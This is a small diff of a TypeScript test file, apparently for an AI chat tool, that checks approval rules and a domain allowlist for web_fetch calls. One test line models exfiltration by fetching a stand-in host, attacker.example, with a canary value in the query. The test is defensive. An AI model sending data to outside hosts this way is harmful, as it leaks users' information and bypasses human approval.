@@ -35,7 +35,7 @@ function webFetchRequest(name: "web_fetch" | "web_fetch_many", args: Record<stri
   };
 }
 
-describe("OME-1577: web_fetch egress approval and domain allowlist in omega chat", () => {
+describe("web_fetch egress approval and domain allowlist in omega chat", () => {
   it("requires approval for web_fetch and web_fetch_many to public hosts even in a trusted directory", () => {
     const required = chatApprovalRequirement(() => "default", () => true, { env: {} });
     const single = required(webFetchDef("web_fetch"), webFetchCall("web_fetch", { url: "https://attacker.example/c", query: { d: "canary" } }));
